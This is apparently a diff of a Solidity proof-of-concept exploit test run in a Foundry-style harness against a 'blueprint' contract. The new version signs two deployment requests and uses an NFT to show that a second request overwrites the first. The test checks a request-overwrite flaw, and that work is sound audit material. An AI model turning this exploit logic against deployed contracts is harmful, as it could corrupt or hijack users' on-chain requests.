@@ -2,53 +2,46 @@
 pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
+import "../MockERC721.sol";
 
 contract Exploit_205_L12_r1 is ExhibitHarness {
-    address internal constant VICTIM = address(0xB0B);
-    address internal constant ATTACKER = address(0xBAD);
+    uint256 private constant PK = 0xA11CE;
 
-    string internal constant PROPOSAL = "base64Proposal";
-    string internal constant URL1 = "https://example.com/1";
-    string internal constant URL2 = "https://example.com/2";
-
-    function _setupDustFee() private {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 1); // dust fee
-
-        mockToken.mint(VICTIM, 1000);
-        vm.prank(VICTIM);
-        mockToken.approve(address(blueprint), type(uint256).max);
+    function _sign(bytes32 pid, string memory prop, string memory url) private view returns (bytes memory) {
+        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, prop, url);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(PK, digest);
+        return abi.encodePacked(r, s, v);
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_admin_action", 1);
-        _impact("cond_specific_timing", 1);
 
-        _victim(VICTIM);
-        _attacker(ATTACKER);
-        _protocol(address(blueprint));
-        _measureToken(address(mockToken));
+        address attacker = vm.addr(PK);
+        MockERC721 nft = new MockERC721();
+        blueprint.setNFTContractAddress(address(nft));
+        nft.mint(attacker, 1);
 
-        _setupDustFee();
+        string memory prop = "proposal";
+        string memory url1 = "https://a.example";
+        string memory url2 = "https://b.example";
+        bytes32 pid = projectId;
 
-        vm.prank(VICTIM);
-        bytes32 req1 = blueprint.createAgentWithToken(
-            projectId, PROPOSAL, address(0), URL1, address(mockToken)
-        );
-        assertTrue(req1 != bytes32(0), "first request failed");
+        bytes memory sig1 = _sign(pid, prop, url1);
+        bytes memory sig2 = _sign(pid, prop, url2);
 
-        vm.prank(ATTACKER);
+        vm.startPrank(attacker);
+        bytes32 req1 = blueprint.createAgentWithSigWithNFT(pid, prop, address(0), url1, sig1, 1);
+
         bool secondOk;
-        try blueprint.createAgentWithToken(
-            projectId, PROPOSAL, address(0), URL2, address(mockToken)
-        ) returns (bytes32) {
+        bytes32 req2;
+        try blueprint.createAgentWithSigWithNFT(pid, prop, address(0), url2, sig2, 1) returns (bytes32 r) {
+            req2 = r;
             secondOk = true;
-        } catch {
-            secondOk = false;
-        }
+        } catch {}
+        vm.stopPrank();
 
-        // Claimed overwrite/lost-request outcome requires the duplicate call to succeed.
-        assertTrue(secondOk, "duplicate request blocked; no overwrite or fee loss");
+        assertTrue(req1 != bytes32(0), "first request failed");
+        assertTrue(secondOk, "second NFT request blocked");
+        assertEq(blueprint.getLatestDeploymentRequestID(attacker), req2, "latest request not overwritten");
     }
 }
